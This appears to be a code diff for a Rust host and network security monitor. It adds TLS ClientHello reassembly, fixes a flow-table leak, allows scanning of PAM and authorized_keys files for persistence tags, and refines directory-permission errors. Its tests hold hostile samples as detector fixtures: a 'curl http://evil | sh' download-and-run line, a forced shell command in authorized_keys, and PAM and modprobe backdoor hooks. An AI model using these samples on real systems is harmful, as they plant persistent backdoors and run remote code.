@@ -356,10 +356,52 @@ pub fn inspect_tls_handshake(payload: &[u8]) -> TlsHandshakeInspection {
     if payload.len() < 5 || payload[0] != 0x16 || payload[1] != 0x03 {
         return out;
     }
-    let rec_len = u16::from_be_bytes([payload[3], payload[4]]) as usize;
-    out.record_total_len = rec_len.saturating_add(5);
-    if payload.len() < 43 || payload[5] != 0x01 {
-        out.confidence = if out.record_total_len > payload.len() {
+    // W8-M18: Reassemble handshake bytes across multiple consecutive TLS
+    // handshake records (0x16 0x03 ...) before parsing ClientHello so
+    // record-split ClientHellos are neither blind nor prematurely marked Complete.
+    const MAX_HS_BYTES: usize = 16 * 1024;
+    let mut hs_buf: Vec<u8> = Vec::new();
+    let mut off = 0usize;
+    let mut record_truncated = false;
+    while off + 5 <= payload.len() && payload[off] == 0x16 && payload[off + 1] == 0x03 {
+        let rec_len = u16::from_be_bytes([payload[off + 3], payload[off + 4]]) as usize;
+        let rec_end = off.saturating_add(5).saturating_add(rec_len);
+        out.record_total_len = rec_end;
+        let avail_end = rec_end.min(payload.len());
+        let chunk = &payload[off + 5..avail_end];
+        let take = chunk.len().min(MAX_HS_BYTES.saturating_sub(hs_buf.len()));
+        hs_buf.extend_from_slice(&chunk[..take]);
+        if rec_end > payload.len() {
+            record_truncated = true;
+            break;
+        }
+        off = rec_end;
+        // Stop once we have the full declared Handshake message length.
+        if hs_buf.len() >= 4 {
+            let declared =
+                ((hs_buf[1] as usize) << 16) | ((hs_buf[2] as usize) << 8) | (hs_buf[3] as usize);
+            if hs_buf.len() >= declared.saturating_add(4) {
+                break;
+            }
+        }
+        if hs_buf.len() >= MAX_HS_BYTES {
+            break;
+        }
+    }
+    if hs_buf.len() < 4 || hs_buf[0] != 0x01 {
+        out.confidence = if record_truncated {
+            TlsParseConfidence::TruncatedOrFragmented
+        } else {
+            TlsParseConfidence::MalformedOrUnknown
+        };
+        return out;
+    }
+    let hs_declared_total =
+        (((hs_buf[1] as usize) << 16) | ((hs_buf[2] as usize) << 8) | (hs_buf[3] as usize))
+            .saturating_add(4);
+    let hs_incomplete = record_truncated || hs_buf.len() < hs_declared_total;
+    if hs_buf.len() < 38 {
+        out.confidence = if hs_incomplete {
             TlsParseConfidence::TruncatedOrFragmented
         } else {
             TlsParseConfidence::MalformedOrUnknown
@@ -367,43 +409,43 @@ pub fn inspect_tls_handshake(payload: &[u8]) -> TlsHandshakeInspection {
         return out;
     }
 
-    let mut pos = 5 + 4 + 2 + 32; // record(5) + hs_hdr(4) + ver(2) + random(32)
-    if pos >= payload.len() {
+    let mut pos = 4 + 2 + 32; // hs_hdr(4) + ver(2) + random(32)
+    if pos >= hs_buf.len() {
         out.confidence = TlsParseConfidence::TruncatedOrFragmented;
         return out;
     }
-    let sid_len = payload[pos] as usize;
+    let sid_len = hs_buf[pos] as usize;
     pos += 1 + sid_len;
-    if pos + 2 > payload.len() {
+    if pos + 2 > hs_buf.len() {
         out.confidence = TlsParseConfidence::TruncatedOrFragmented;
         return out;
     }
-    let cs_len = u16::from_be_bytes([payload[pos], payload[pos + 1]]) as usize;
+    let cs_len = u16::from_be_bytes([hs_buf[pos], hs_buf[pos + 1]]) as usize;
     out.cipher_suite_count = cs_len / 2;
     pos += 2 + cs_len;
-    if pos + 1 > payload.len() {
+    if pos + 1 > hs_buf.len() {
         out.confidence = TlsParseConfidence::TruncatedOrFragmented;
         return out;
     }
-    let comp_len = payload[pos] as usize;
+    let comp_len = hs_buf[pos] as usize;
     pos += 1 + comp_len;
-    if pos + 2 > payload.len() {
+    if pos + 2 > hs_buf.len() {
         out.confidence = TlsParseConfidence::TruncatedOrFragmented;
         return out;
     }
-    let ext_total = u16::from_be_bytes([payload[pos], payload[pos + 1]]) as usize;
+    let ext_total = u16::from_be_bytes([hs_buf[pos], hs_buf[pos + 1]]) as usize;
     pos += 2;
-    let ext_end = pos.saturating_add(ext_total).min(payload.len());
+    let ext_end = pos.saturating_add(ext_total).min(hs_buf.len());
 
     while pos + 4 <= ext_end {
-        let ext_type = u16::from_be_bytes([payload[pos], payload[pos + 1]]);
-        let ext_len = u16::from_be_bytes([payload[pos + 2], payload[pos + 3]]) as usize;
+        let ext_type = u16::from_be_bytes([hs_buf[pos], hs_buf[pos + 1]]);
+        let ext_len = u16::from_be_bytes([hs_buf[pos + 2], hs_buf[pos + 3]]) as usize;
         pos += 4;
-        if pos + ext_len > payload.len() {
+        if pos + ext_len > hs_buf.len() {
             break;
         }
         out.extension_count = out.extension_count.saturating_add(1);
-        let body = &payload[pos..pos + ext_len];
+        let body = &hs_buf[pos..pos + ext_len];
         match ext_type {
             0x000a if body.len() >= 2 => {
                 // supported_groups: detect Post-Quantum hybrid KEX (X25519MLKEM768=0x11ec, X25519Kyber768=0x6399)
@@ -456,7 +498,7 @@ pub fn inspect_tls_handshake(payload: &[u8]) -> TlsHandshakeInspection {
 
     out.confidence = if out.ech_present {
         TlsParseConfidence::EncryptedClientHelloEch
-    } else if out.record_total_len > payload.len() {
+    } else if hs_incomplete {
         TlsParseConfidence::TruncatedOrFragmented
     } else {
         TlsParseConfidence::Complete
@@ -520,10 +562,12 @@ impl FlowReassembler {
             dport,
             proto,
         };
-        // Evict stale entry if TTL elapsed
+        // Evict stale entry if TTL elapsed (WRD-13: also remove from `self.order`
+        // so repeated TTL expirations cannot leak `VecDeque` entries unboundedly).
         if let Some(existing) = self.flows.get(&key) {
             if ts_ns.saturating_sub(existing.last_ts_ns) > REASSEMBLY_TTL_NS {
                 self.flows.remove(&key);
+                self.order.retain(|k| k != &key);
             }
         }
         if !self.flows.contains_key(&key) {
@@ -857,8 +901,16 @@ pub fn is_privacy_refused_path(path: &str) -> bool {
 /// Never returns raw file contents — emits ONLY behavioral pattern tags.
 /// Returns true when `path` is a known Linux persistence configuration surface
 /// eligible for bounded, `O_NOFOLLOW` content-level inspection.
+/// WRD-14: Persistence configuration surfaces scanned strictly for static
+/// behavioral tags (zero raw file contents ever returned or logged) while
+/// keeping private keys, `/etc/shadow`, and generic entropy sampling refused.
+fn is_tag_only_persistence_surface(path: &str) -> bool {
+    let p = path.to_ascii_lowercase();
+    p.starts_with("/etc/pam.d/") || p.ends_with("/.ssh/authorized_keys")
+}
+
 pub fn is_persistence_artifact_path(path: &str) -> bool {
-    if is_privacy_refused_path(path) {
+    if is_privacy_refused_path(path) && !is_tag_only_persistence_surface(path) {
         return false;
     }
     let p = path.to_ascii_lowercase();
@@ -885,7 +937,8 @@ pub fn inspect_persistence_content_safe(
     path: &str,
     bytes: &[u8],
 ) -> Option<PersistenceBlindSpotFinding> {
-    if is_privacy_refused_path(path) || bytes.is_empty() {
+    if (is_privacy_refused_path(path) && !is_tag_only_persistence_surface(path)) || bytes.is_empty()
+    {
         return None;
     }
     let slice = &bytes[..bytes.len().min(MAX_CONTENT_INSPECT_BYTES)];
@@ -1106,11 +1159,23 @@ impl std::fmt::Display for AtomicWriteError {
     fn fmt(&self, f: &mut std::fmt::Formatter<'_>) -> std::fmt::Result {
         match self {
             AtomicWriteError::InvalidParentDir(m) => write!(f, "invalid parent directory: {m}"),
-            AtomicWriteError::UnsafeParentPermissions { path, mode } => write!(
-                f,
-                "insecure world-writable parent directory {} (mode={mode:#o})",
-                path.display()
-            ),
+            AtomicWriteError::UnsafeParentPermissions { path, mode } => {
+                // Report the actual hazard: group-write and world-write are distinct
+                // refusals, and conflating them produced a misleading "world-writable"
+                // message for a merely group-writable parent.
+                let hazard = if mode & 0o002 != 0 {
+                    "world-writable"
+                } else if mode & 0o020 != 0 {
+                    "group-writable"
+                } else {
+                    "insecure-permission"
+                };
+                write!(
+                    f,
+                    "insecure {hazard} parent directory {} (mode={mode:#o})",
+                    path.display()
+                )
+            }
             AtomicWriteError::PreRename(e) => write!(f, "pre-rename atomic write failed: {e}"),
             AtomicWriteError::PostRenameDirSyncUnconfirmed(e) => write!(
                 f,
@@ -1243,8 +1308,9 @@ pub fn atomic_write_0600_nofollow_strict(
             std::io::Error::other("atomic_write did not publish"),
         )),
         Err(e) => {
-            let msg = e.to_string();
+            let msg = format!("{e:#}");
             if msg.contains("world writable")
+                || msg.contains("group writable")
                 || msg.contains("group/world-writable")
                 || msg.contains("group-writable")
                 || msg.contains("world-writable")
@@ -1680,11 +1746,17 @@ mod tests {
         assert!(content.matched_tags.contains(&"systemd_exec_from_tmp"));
 
         // Privacy refusal: NEVER inspect private keys or authorized_keys
+        // WRD-14: authorized_keys is scanned for tag-only persistence patterns
+        // (zero raw content logged) while private keys and /etc/shadow stay refused.
         assert!(inspect_persistence_content_safe(
             "/root/.ssh/authorized_keys",
-            b"ssh-rsa AAA... curl http://evil | sh",
+            b"command=\"/bin/sh -i\" ssh-rsa AAA... curl http://evil | sh",
         )
-        .is_none());
+        .is_some_and(|f| f.matched_tags.contains(&"ssh_authorized_keys_forced_cmd")));
+        assert!(
+            inspect_persistence_content_safe("/root/.ssh/id_rsa", b"curl http://evil | sh",)
+                .is_none()
+        );
     }
 
     #[test]
@@ -1942,11 +2014,14 @@ mod tests {
         )
         .is_some());
         // Privacy boundary: /etc/pam.d/ and authorized_keys stay refused for raw content reads
+        // WRD-14: /etc/pam.d/* is scanned for tag-only backdoor patterns (pam_exec.so).
         assert!(inspect_persistence_content_safe(
             "/etc/pam.d/sshd",
             b"auth optional pam_exec.so /tmp/steal.sh\n"
         )
-        .is_none());
+        .is_some_and(
+            |f| f.matched_tags.contains(&"pam_exec_backdoor") && f.severity == Severity::Critical
+        ));
         assert!(inspect_persistence_content_safe(
             "/etc/modprobe.d/evil.conf",
             b"install usb-storage /tmp/pwn.sh\n"
@@ -2069,8 +2144,13 @@ mod tests {
         let gw_dir = dir.join("group_writable");
         std::fs::create_dir_all(&gw_dir).unwrap();
         std::fs::set_permissions(&gw_dir, std::fs::Permissions::from_mode(0o775)).unwrap();
-        atomic_write_0600_nofollow_strict(&gw_dir.join("state.json"), b"{}")
-            .expect("group-writable parent owned by this process is accepted");
+        // WRD-24: Group-writable (0o020) parent directories are now refused under strict policy.
+        let gw_err = atomic_write_0600_nofollow_strict(&gw_dir.join("state.json"), b"{}")
+            .expect_err("WRD-24: group-writable parent directory must be refused");
+        assert!(matches!(
+            &gw_err,
+            AtomicWriteError::UnsafeParentPermissions { .. }
+        ));
 
         // P0 #3: Transactional rollback on write failure (read-only dir) keeps memory == disk
         let ro_dir = dir.join("ro_dir");
